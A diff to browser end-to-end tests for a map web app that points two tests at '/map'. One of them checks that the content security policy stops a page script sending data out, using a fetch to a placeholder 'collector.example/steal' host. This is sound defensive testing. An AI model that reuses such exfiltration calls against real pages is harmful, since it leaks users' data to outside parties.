@@ -54,7 +54,7 @@ test("the map, a place page and the add-a-place map load with nothing blocked", 
   context,
   baseURL,
 }) => {
-  await page.goto("/");
+  await page.goto("/map");
   await expect(page.locator(".leaflet-tile-loaded").first()).toBeVisible();
   expect(await violations(page)).toEqual([]);
 
@@ -91,7 +91,7 @@ test("a script on the page cannot send data to a site the policy does not name",
       headers: { "access-control-allow-origin": "*" },
     }),
   );
-  await page.goto("/");
+  await page.goto("/map");
   const sent = await page.evaluate(() =>
     fetch("https://collector.example/steal?c=1").then(
       () => true,
